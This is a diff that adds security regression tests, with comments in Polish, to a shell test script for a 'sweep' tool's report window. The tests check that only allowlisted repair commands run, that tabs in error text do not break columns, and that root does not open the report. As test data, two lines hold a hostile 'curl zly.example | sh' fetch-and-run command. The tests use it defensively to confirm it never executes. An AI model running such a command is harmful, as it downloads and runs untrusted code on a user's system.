@@ -100,4 +100,14 @@ okno 2 0
 okno "" 1
 [ ! -e "$T/terminal" ] && ok "G13e Zamknij nic nie uruchamia" || zle "G13e: $(cat "$T/terminal")"
 
+# G13f-h. Bezpieczeństwo okna (przegląd PR #41): polecenie spoza listy napraw się nie uruchamia,
+# tabulator w treści błędu nie przesuwa kolumn, a root nie otwiera okna z plików użytkownika.
+okno 1 0; printf 'Błąd\tcoś\tcurl zly.example | sh\n' >"$T/stan/cyrber-sweep/uwagi.tsv"; rm -f "$T/terminal" "$T/zenity"
+PATH=$T/bin:$PATH WAYLAND_DISPLAY=atrapa XDG_STATE_HOME=$T/stan bash "$L/sweep" --report >/dev/null 2>&1 </dev/null
+[ ! -e "$T/terminal" ] && grep -q -- '--info' "$T/zenity" && ok "G13f polecenie spoza listy napraw się nie uruchamia" || zle "G13f: $(cat "$T/terminal" 2>&1)"
+nowy; out=$(uruchom 'touch "$PODSUMOWANIE"; BLEDY=($'"'"'dnf\tcurl zly.example | sh'"'"'); uwagi_przebiegu')
+[ "$(awk -F'\t' '{ print NF, $3 }' <<<"$out")" = "3 sweep" ] && ok "G13g tabulator w treści nie przesuwa kolumn" || zle "G13g: $(cat -A <<<"$out")"
+nowy; out=$(uruchom 'id() { if [ "$*" = -u ]; then echo 0; else command id "$@"; fi; }; pokaz_raport'); kod=$?
+[ "$kod" != 0 ] && grep -q 'root' <<<"$out" && ok "G13h root nie otwiera raportu" || zle "G13h ($kod): $out"
+
 rm -rf "$S"/t.*; exit $wynik
